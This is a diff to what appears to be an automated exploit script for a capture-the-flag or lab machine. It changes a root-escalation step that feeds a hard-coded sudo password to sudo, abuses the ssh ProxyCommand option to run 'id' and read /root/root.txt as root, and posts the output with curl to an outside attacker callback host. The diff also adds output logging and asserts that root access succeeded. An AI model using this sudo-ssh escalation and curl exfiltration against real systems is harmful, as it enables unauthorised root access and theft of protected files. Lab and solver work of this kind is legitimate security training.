@@ -188,10 +188,13 @@ def main():
     # the effective identity and Root Flag to the independent attacker callback.
     root_command = (
         "printf '%s\\n' 'manchesterunited' | sudo -S -p '' "
-        "/usr/bin/ssh -o ProxyCommand='(id; cat /root/root.txt) | "
+        "/usr/bin/ssh -o ProxyCommand='sh -c \"id; cat /root/root.txt\" | "
         "curl -fsS -o /dev/null -X POST --data-binary @- http://cozy-attacker:8000/root' x"
     )
-    run_ssh(recovered, root_command)
+    root_result = run_ssh(recovered, root_command)
+    print(f"Root ProxyCommand SSH exit: {root_result.returncode}")
+    print(f"Root ProxyCommand SSH stdout: {root_result.stdout!r}")
+    print(f"Root ProxyCommand SSH stderr: {root_result.stderr!r}")
     root_output = wait_for("root").decode("utf-8", "replace")
     assert "uid=0(root)" in root_output, f"ProxyCommand did not execute as root: {root_output!r}"
     assert EXPECTED["root"] in root_output, f"ProxyCommand did not disclose the exact Root Flag: {root_output!r}"
